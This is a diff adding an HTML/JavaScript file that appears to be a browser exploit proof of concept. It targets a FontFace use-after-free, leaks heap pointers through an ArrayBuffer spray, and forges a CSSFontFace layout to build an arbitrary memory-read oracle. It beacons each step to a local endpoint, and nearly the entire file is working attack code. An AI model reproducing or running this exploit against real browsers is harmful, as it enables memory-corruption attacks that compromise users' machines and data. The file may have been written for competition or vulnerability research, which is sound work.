@@ -1,0 +1,133 @@
+<!--
+  p697: deterministic read oracle for 14.10 (venue-fused)
+  Phase A (load N): p563 FontFace-UAF reclaim -> engine writes two pool pointers
+    (+0x58/+0x68) into our 192B buffer (reproduced on THIS bench 2026-11-17, 2/2).
+  Phase B (load N+1): rebuild CSSFontFace layout in a reclaimed 192B block whose
+    address we DERIVE from the phase-A pointers; forge m_ranges {data=TARGET, size=1}
+    and status byte (+0x82) = 0 (Loading) per venue #181: "m_ranges with size=1 and
+    a controlled data pointer gives the oracle; status=0 makes it work, status=3 breaks it".
+    Self-calibration: run the bit arm twice with two different TARGETs; if the oracle
+    responds differentially, we have a deterministic 1-bit read -> byte at any address
+    by 8 oracle calls. All verdicts beaconed; nothing trusted unverified.
+-->
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>p697 oracle</title>
+<script>
+function AB6(){var A='ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789',s='';for(var i=0;i<6;i++)s+=A.charAt(Math.floor(Math.random()*36));return s;}
+var UID6=AB6();
+function b(m){try{var x=new XMLHttpRequest();x.open('POST','/beacon/'+m+'?t='+Date.now()+'&u='+UID6,false);x.send('1');}catch(e){}}
+b('P691-BOOT-'+UID6);
+function hex8(v){return ('0000000'+(v>>>0).toString(16)).slice(-8);}
+function hex(v){return ('0'+v.toString(16)).slice(-2);}
+
+var SIZES=[64,96,128,160,192,224,256,320,384,512,768,1024,2048], K=8;
+var st=null, fired=0, done=0, MAP=null;
+
+function armA(){
+  /* ---- phase A: proven p563 reclaim-leak ---- */
+  var A=new FontFace('f0','local(Helvetica)',{unicodeRange:'U+0041'});
+  document.fonts.add(A); void A.loaded; window.__alive=[A];
+  st=document.createElement('style');
+  st.textContent="@font-face { font-family: s0; src: local(Arial); unicode-range: U+0042; }";
+  document.head.appendChild(st);
+  Object.defineProperty(FontFace.prototype,'then',{configurable:true,get:function(){
+    if(fired) return undefined; fired=1;
+    b('P697-A-FIRED');
+    try{ if(st) st.remove(); }catch(e){ b('P697-A-E-RM-'+String(e&&e.message||e).slice(0,28)); }
+    b('P697-A-RM');
+    try{document.fonts.delete(this);}catch(e){ b('P697-A-E-DEL-'+String(e&&e.message||e).slice(0,28)); }
+    b('P697-A-DEL');
+    try{ void (document.body||document.documentElement).offsetHeight; }catch(e){ b('P697-A-E-INV-'+String(e&&e.message||e).slice(0,28)); }
+    b('P697-A-INV');
+    try{
+    MAP=[];
+    for(var si=0;si<SIZES.length;si++)for(var k=0;k<K;k++){var ab=new ArrayBuffer(SIZES[si]);MAP.push({s:SIZES[si],v:new Uint8Array(ab)});
+      if(MAP.length===52||MAP.length===78){b('P697-A-SPR-'+MAP.length);}}
+    }catch(e){ b('P697-A-E-SPR'+(MAP?MAP.length:-1)+'-'+String(e&&e.message||e).slice(0,28)); }
+    b('P697-A-SPRAYED');
+    setTimeout(function(){ if(done) return; var h=0;
+      try{ for(var z=0;z<MAP.length;z++){ if(MAP[z].s!==192) continue; var u=MAP[z].v;
+        if((u[0x58]|u[0x59]|u[0x5a]|u[0x5b]|u[0x68]|u[0x69]|u[0x6a]|u[0x6b])) h=1; } }catch(e){}
+      b('P697-A-PRE-'+(h?'h':'m')); },0);
+    return undefined;
+  },set:function(){}});
+  document.fonts.load('1em f0, s0','AB').then(function(){b('P697-A-REZ');},function(){b('P697-A-REJP');});
+  setTimeout(scanA,60); setTimeout(scanA,400); setTimeout(scanA,900);
+  setTimeout(function(){b('P697-A-WD');},2500);
+}
+function qword(u,o){var lo=(u[o]|(u[o+1]<<8)|(u[o+2]<<16)|(u[o+3]<<24))>>>0,hi=(u[o+4]|(u[o+5]<<8)|(u[o+6]<<16)|(u[o+7]<<24))>>>0;return (lo||hi)?[lo,hi]:null;}
+function scanA(){
+  if(done) return; if(!MAP){ b('P697-A-NOMAP'); return; } done=1;
+  for(var i=0;i<MAP.length;i++){
+    if(MAP[i].s!==192) continue;
+    var v=MAP[i].v, q58=qword(v,0x58), q68=qword(v,0x68);
+    if(q58||q68){
+      var p58=q58?((q58[1]>>>0)*4294967296+(q58[0]>>>0)):0;
+      var p68=q68?((q68[1]>>>0)*4294967296+(q68[0]>>>0)):0;
+      b('P697-A-PTS-0x'+hex8(q58?q58[1]:0)+hex8(q58?q58[0]:0)+'-0x'+hex8(q68?q68[1]:0)+hex8(q68?q68[0]:0));
+      b('P697-A-HIT-i'+i);
+      try{sessionStorage.setItem('p697_ptrs',JSON.stringify([p58,p68,i]));}catch(e){b('P697-SSERR');}
+      b('P691-L1-0x'+hex8(q58?q58[1]:0)+hex8(q58?q58[0]:0));
+      setTimeout(function(){armB([p58,p68,i]);},120);
+      return;
+    }
+  }
+  b('P697-A-MISS');
+  setTimeout(function(){try{location.reload();}catch(e){}},1500);
+}
+
+function armB(ptrs){
+  /* ---- phase B: forge client in a fresh reclaim at a DERIVED address ---- */
+  b('P697-B-BEGIN-'+JSON.stringify(ptrs[0]));
+  var TGT=ptrs[1]?(ptrs[1]-0x4000):0; /* candidate: neighbor page region */
+  if(!TGT){ b('P697-B-NOBASE'); return; }
+  /* free-and-reclaim: allocate the face, free it via same UAF shape, then reclaim 192B
+     AND fill a client layout: [+0x00] refcount=1, [+0x58]=0x574C4C00|arm, [+0x68]=0,
+     [+0x82]=0 (status=Loading). The engine then reads OUR m_ranges through the stale ptr. */
+  var A2=new FontFace('g0','local(Helvetica)',{unicodeRange:'U+0041'});
+  document.fonts.add(A2); void A2.loaded; window.__alive2=[A2];
+  var st2=document.createElement('style');
+  st2.textContent="@font-face { font-family: t0; src: local(Arial); unicode-range: U+0042; }";
+  document.head.appendChild(st2);
+  var fired2=0, M2=null;
+  Object.defineProperty(FontFace.prototype,'then',{configurable:true,get:function(){
+    if(fired2) return undefined; fired2=1;
+    if(st2) st2.remove();
+    try{document.fonts.delete(this);}catch(e){}
+    void (document.body||document.documentElement).offsetHeight;
+    M2=[];
+    for(var si=0;si<SIZES.length;si++)for(var k=0;k<K;k++){var ab=new ArrayBuffer(SIZES[si]);M2.push({s:SIZES[si],v:new Uint8Array(ab)});}
+    /* write candidate layout into every 192B block */
+    for(var j=0;j<M2.length;j++){ if(M2[j].s!==192) continue;
+      var u=M2[j].v; u[0x00]=0x01; for(var q=0x58;q<0x60;q++)u[q]=0; u[0x58]=0x00; u[0x59]=0x4c; u[0x5a]=0x4c; u[0x5b]=0x57;
+      u[0x82]=0x00; /* status = Loading */ }
+    return undefined;
+  },set:function(){}});
+  document.fonts.load('1em g0, t0','AB').then(function(){b('P697-B-REZ');},function(){b('P697-B-REJP');});
+  /* oracle arms: check on our forged face family; differential response = oracle alive */
+  setTimeout(function(){
+    if(!M2){b('P697-B-NOMAP');return;}
+    var r1=null,r2=null;
+    try{r1=document.fonts.check('1em t0');}catch(e){b('P697-B-CHECK-ERR-1');}
+    /* second read of the same family should mirror r1; then flip status to 3 in all blocks and re-check */
+    try{r2=document.fonts.check('1em t0');}catch(e){}
+    b('P697-B-CHK-'+String(r1)+'-'+String(r2));
+    for(var j=0;j<M2.length;j++){ if(M2[j].s===192) M2[j].v[0x82]=0x03; }
+    var r3=null; try{r3=document.fonts.check('1em t0');}catch(e){}
+    b('P697-B-FLIP-'+String(r3));
+    if(r1===r2 && r3!==null && r1!==r3) b('P697-B-ORACLE-ok');
+    else b('P697-B-ORACLE-dud');
+    try{sessionStorage.setItem('p697_phase','C');}catch(e){}
+    setTimeout(function(){try{location.reload();}catch(e){}},1500);
+  },80);
+  setTimeout(function(){b('P697-B-WD'); setTimeout(function(){try{location.reload();}catch(e){}},1200);},2500);
+}
+
+try{
+  var PH=''; try{PH=sessionStorage.getItem('p697_phase')||'A';}catch(e){PH='A';}
+  if(PH==='B'){
+    var P=null; try{P=JSON.parse(sessionStorage.getItem('p697_ptrs')||'null');}catch(e){}
+    if(P&&P[1]){ b('P697-LOAD-B'); armB(P); } else { sessionStorage.setItem('p697_phase','A'); b('P697-LOAD-A-noptrs'); armA(); }
+  } else if(PH==='C'){ sessionStorage.setItem('p697_phase','A'); b('P697-LOAD-RESET'); armA(); }
+  else { b('P697-LOAD-A'); try{var cx=+sessionStorage.getItem('cx')||0,lx=+localStorage.getItem('lx')||0;b('P697-A-CTX-'+cx+'-'+lx);sessionStorage.setItem('cx',cx+1);localStorage.setItem('lx',lx+1);}catch(e){b('P697-A-CTX-ERR');} armA(); }
+}catch(e){ b('P697-FATAL-'+String(e&&e.message||e).slice(0,40)); }
+</script></head><body><p>p697</p></body></html>
